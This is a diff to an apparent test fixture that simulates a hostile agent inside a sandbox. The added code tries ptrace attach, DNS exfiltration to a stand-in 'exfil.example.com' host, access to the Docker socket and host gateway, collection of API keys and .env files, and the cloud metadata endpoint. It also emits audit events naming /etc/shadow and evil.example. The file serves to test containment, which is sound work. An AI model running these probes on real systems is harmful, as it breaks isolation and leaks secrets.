@@ -39,6 +39,8 @@ if behavior == "invalid_before_ready":
     sys.exit(0)
 
 request = json.loads(sys.stdin.readline())
+if behavior == "audit_before_ready":  # the agent's import made an escape-shaped call
+    send({"kind": "audit", "event": "resolve", "target": "import-time.example"})
 send({"kind": "ready"})
 
 if behavior == "complete":
@@ -270,11 +272,35 @@ elif behavior == "eat_memory":
     blocks = []
     while True:
         blocks.append(b"\x01" * (16 * 1024 * 1024))
+elif behavior == "audit":
+    for event, target in (
+        ("connect", "1.1.1.1:443"),
+        ("resolve", "evil.example"),
+        ("open", "/etc/shadow"),
+        ("exec", "echo"),
+        ("ctypes", "ptrace"),
+    ):
+        send({"kind": "audit", "event": event, "target": target})
+    result()
+elif behavior == "audit_before_ready":
+    result(output={"text": "imported"})
+elif behavior == "audit_flood":
+    for number in range(10):
+        send({"kind": "audit", "event": "connect", "target": f"10.0.0.{number}:9"})
+    result()
 elif behavior == "escape":
     # What a hostile agent tries first. Each attempt reports whether it was blocked.
+    # The audit hook is detection only; the container is what refuses the attempts.
     import ctypes
     import errno
     import socket
+
+    from agenttrust.runner.audit import install
+
+    def send_audit(event, target):
+        send({"kind": "audit", "event": event, "target": str(target)[:253]})
+
+    install(send_audit)
 
     attempts = {}
     # An optional second argument names the attempts to make (comma-separated), so a test
@@ -373,6 +399,133 @@ elif behavior == "escape":
     attempt("docker_host_gateway", lambda: connect("172.17.0.1", 2375))
     attempt("internet", lambda: connect("1.1.1.1", 443))
     attempt("dns_lookup", lambda: socket.getaddrinfo("example.com", 443) and "resolved")
+
+    def ancestors():
+        seen = set()
+        pid = os.getpid()
+        while pid and pid not in seen:
+            seen.add(pid)
+            try:
+                text = Path(f"/proc/{pid}/status").read_text(encoding="utf-8")
+            except OSError:
+                break
+            ppid = 0
+            for line in text.splitlines():
+                if line.startswith("PPid:"):
+                    ppid = int(line.split()[1])
+            if ppid in {0, pid}:
+                break
+            pid = ppid
+        return seen
+
+    def ptrace_attach():
+        # In this container the agent is pid 1, the container's init, so pid 1 is
+        # the agent itself. Attaching to it would attach to this process. There is
+        # no process outside this tree; the symbol lookup is still recorded.
+        libc = ctypes.CDLL(None, use_errno=True)
+        if libc.ptrace is None:  # the audit hook records the lookup
+            return "ptrace is missing"
+        if 1 not in ancestors():
+            if libc.ptrace(16, 1, None, None) == 0:
+                return "attached to pid 1"
+            raise OSError(ctypes.get_errno(), "ptrace")
+        return None
+
+    def dns_exfiltration():
+        resolved = False
+        try:
+            socket.getaddrinfo("c2VjcmV0.exfil.example.com", 53)
+            resolved = True
+        except OSError:
+            resolved = False
+        answered = False
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.settimeout(2)
+            sock.connect(("8.8.8.8", 53))
+            query = b"\x00\x01\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+            sock.send(query + b"\x03exf\x07example\x03com\x00\x00\x01\x00\x01")
+            sock.recv(512)
+            answered = True
+        except OSError:
+            answered = False
+        if resolved or answered:
+            return "a resolver or 8.8.8.8 answered"
+        return None
+
+    def platform_services():
+        for port in (2375, 2376, 22):
+            try:
+                socket.create_connection(("172.17.0.1", port), timeout=2).close()
+            except OSError:
+                continue
+            else:
+                return f"reached 172.17.0.1:{port}"
+        try:
+            with Path("/var/run/docker.sock").open("rb"):
+                return "opened the docker socket"
+        except OSError:
+            return None
+
+    def environment_secrets():
+        leaked = [
+            name for name in ("OPENAI_API_KEY", "AWS_SECRET_ACCESS_KEY") if os.environ.get(name)
+        ]
+        allowed = {
+            "HOME",
+            "TMPDIR",
+            "LANG",
+            "LC_ALL",
+            "PATH",
+            "HOSTNAME",
+            "PYTHONHASHSEED",
+            "PYTHONDONTWRITEBYTECODE",
+            "PYTHONUNBUFFERED",
+            "PYTHONPATH",
+            "AGENTTRUST_SANDBOX",
+            "PYTHON_VERSION",
+            "PYTHON_SHA256",
+            "GPG_KEY",
+            "PYTHON_PIP_VERSION",
+            "PYTHON_GET_PIP_URL",
+            "PYTHON_GET_PIP_SHA256",
+            "PYTHON_SETUPTOOLS_VERSION",
+        }
+        extra = sorted(set(os.environ) - allowed)
+        dotenv = [
+            str(path.relative_to("/project"))
+            for path in Path("/project").rglob("*")
+            if path.is_file() and path.name == ".env"
+        ]
+        if leaked or extra or dotenv:
+            return f"leaked={leaked} extra={extra} dotenv={dotenv}"
+        return None
+
+    def metadata_through_proxy():
+        import urllib.error
+        import urllib.request
+
+        codes = []
+        for url in (
+            "http://169.254.169.254/latest/meta-data/",
+            "http://10.255.255.1/",
+        ):
+            try:
+                with urllib.request.urlopen(url, timeout=3) as response:  # noqa: S310
+                    return f"opened {url} status {response.status}"
+            except urllib.error.HTTPError as error:
+                codes.append(error.code)
+            except OSError as error:
+                codes.append(type(error).__name__)
+        if codes == [403, 403]:
+            return None
+        return f"codes {codes}"
+
+    attempt("ptrace_attach", ptrace_attach)
+    attempt("dns_exfiltration", dns_exfiltration)
+    attempt("platform_services", platform_services)
+    attempt("environment_secrets", environment_secrets)
+    attempt("metadata_through_proxy", metadata_through_proxy)
     attempt("fork_bomb", fork_bomb)
     attempt("fill_tmp", lambda: fill("/tmp"))
     attempt("fill_work", lambda: fill(os.environ["HOME"]))
